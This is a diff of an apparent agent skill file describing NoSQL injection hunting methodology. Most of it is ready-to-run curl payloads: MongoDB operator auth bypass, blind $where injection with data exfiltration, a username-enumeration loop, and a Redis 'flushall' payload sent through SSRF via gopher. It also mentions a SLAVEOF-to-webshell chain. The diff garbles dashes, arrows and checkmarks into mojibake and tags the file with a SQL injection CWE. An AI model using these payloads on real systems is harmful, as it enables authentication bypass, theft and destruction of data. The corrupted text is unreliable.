@@ -1,21 +1,22 @@
----
+﻿---
 name: hunt-nosqli
-description: Hunt NoSQL Injection — MongoDB operator injection ($where, $regex, $gt, $ne), CouchDB, Redis command injection, auth bypass via NoSQLi, data dump. Use when target uses MongoDB/Mongoose, CouchDB, Redis, or shows NoSQL error messages.
+cwe: [CWE-89]
+description: Hunt NoSQL Injection â€” MongoDB operator injection ($where, $regex, $gt, $ne), CouchDB, Redis command injection, auth bypass via NoSQLi, data dump. Use when target uses MongoDB/Mongoose, CouchDB, Redis, or shows NoSQL error messages.
 sources: hackerone_public
 report_count: 14
 ---
 
-# HUNT-NOSQLI — NoSQL Injection
+# HUNT-NOSQLI â€” NoSQL Injection
 
 ## Crown Jewel Targets
 
 NoSQL injection is most valuable when it bypasses authentication (Critical) or leaks the entire user collection (High).
 
 **Highest-value chains:**
-- **MongoDB auth bypass** — `{"username": {"$gt": ""}, "password": {"$gt": ""}}` logs in as first user in collection (usually admin)
-- **$where JS injection** — if $where is enabled: blind injection → data exfil
-- **Redis command injection** — via SSRF or direct TCP, SLAVEOF attacker-ip → config write → webshell
-- **Elasticsearch injection** — _search endpoint with Groovy script injection (pre-5.0) → RCE
+- **MongoDB auth bypass** â€” `{"username": {"$gt": ""}, "password": {"$gt": ""}}` logs in as first user in collection (usually admin)
+- **$where JS injection** â€” if $where is enabled: blind injection â†’ data exfil
+- **Redis command injection** â€” via SSRF or direct TCP, SLAVEOF attacker-ip â†’ config write â†’ webshell
+- **Elasticsearch injection** â€” _search endpoint with Groovy script injection (pre-5.0) â†’ RCE
 
 ---
 
@@ -44,14 +45,14 @@ Any endpoint accepting JSON body with username/password
 
 ## Step-by-Step Hunting Methodology
 
-### Phase 1 — Auth Bypass (MongoDB)
+### Phase 1 â€” Auth Bypass (MongoDB)
 ```bash
 # Operator injection in JSON body
 curl -s -X POST https://$TARGET/api/login \
   -H "Content-Type: application/json" \
   -d '{"username": {"$gt": ""}, "password": {"$gt": ""}}'
 
-# Regex wildcard — match any username
+# Regex wildcard â€” match any username
 curl -s -X POST https://$TARGET/api/login \
   -H "Content-Type: application/json" \
   -d '{"username": {"$regex": ".*"}, "password": {"$regex": ".*"}}'
@@ -67,7 +68,7 @@ curl -s -X POST https://$TARGET/api/login \
   -d '{"username": {"$in": ["admin","administrator","root"]}, "password": {"$ne": "x"}}'
 ```
 
-### Phase 2 — URL Parameter Injection
+### Phase 2 â€” URL Parameter Injection
 ```bash
 # Array notation (Express/PHP-style)
 curl "https://$TARGET/api/users?username[$gt]=&password[$gt]="
@@ -78,13 +79,13 @@ curl "https://$TARGET/api/login" \
   --data "username[$gt]=&password[$gt]="
 ```
 
-### Phase 3 — $where Blind Injection (time-based)
+### Phase 3 â€” $where Blind Injection (time-based)
 ```bash
 # Test if $where is enabled (time-based detection, 5s delay)
 curl -s -X POST https://$TARGET/api/search \
   -H "Content-Type: application/json" \
   -d '{"q": {"$where": "function(){var d=new Date();while(new Date()-d<5000){}; return true;}"}}'
-# If response takes 5+ seconds → $where injection confirmed
+# If response takes 5+ seconds â†’ $where injection confirmed
 
 # Blind data exfil (username starts with 'a'?)
 curl -s -X POST https://$TARGET/api/search \
@@ -92,7 +93,7 @@ curl -s -X POST https://$TARGET/api/search \
   -d '{"q": {"$where": "function(){if(this.username.match(/^a/)){sleep(3000);} return true;}"}}'
 ```
 
-### Phase 4 — Data Dump via Regex
+### Phase 4 â€” Data Dump via Regex
 ```bash
 # Enumerate usernames character by character
 for c in a b c d e f g h i j k l m n o p q r s t u v w x y z; do
@@ -103,7 +104,7 @@ for c in a b c d e f g h i j k l m n o p q r s t u v w x y z; do
 done
 ```
 
-### Phase 5 — Automation
+### Phase 5 â€” Automation
 ```bash
 # nosqlmap
 pip3 install nosqlmap
@@ -113,7 +114,7 @@ nosqlmap -u "https://$TARGET/api/login" --attack 1
 nosqlmap -u "https://$TARGET/api/login" --attack 2
 ```
 
-### Phase 6 — Redis via SSRF
+### Phase 6 â€” Redis via SSRF
 ```bash
 # If SSRF found, probe internal Redis via gopher://
 curl "https://$TARGET/fetch?url=gopher://127.0.0.1:6379/_*1%0d%0a%248%0d%0aflushall%0d%0a"
@@ -147,9 +148,9 @@ curl "https://$TARGET/fetch?url=gopher://127.0.0.1:6379/_*1%0d%0a%248%0d%0aflush
 
 ## Validation
 
-✅ Auth bypass: logged in without valid credentials, received valid session token
-✅ Data dump: returned users/documents you shouldn't have access to
-✅ Blind injection: confirmed via time-delay (>4 seconds consistent)
+âœ… Auth bypass: logged in without valid credentials, received valid session token
+âœ… Data dump: returned users/documents you shouldn't have access to
+âœ… Blind injection: confirmed via time-delay (>4 seconds consistent)
 
 **Severity:**
 - Auth bypass as admin: Critical
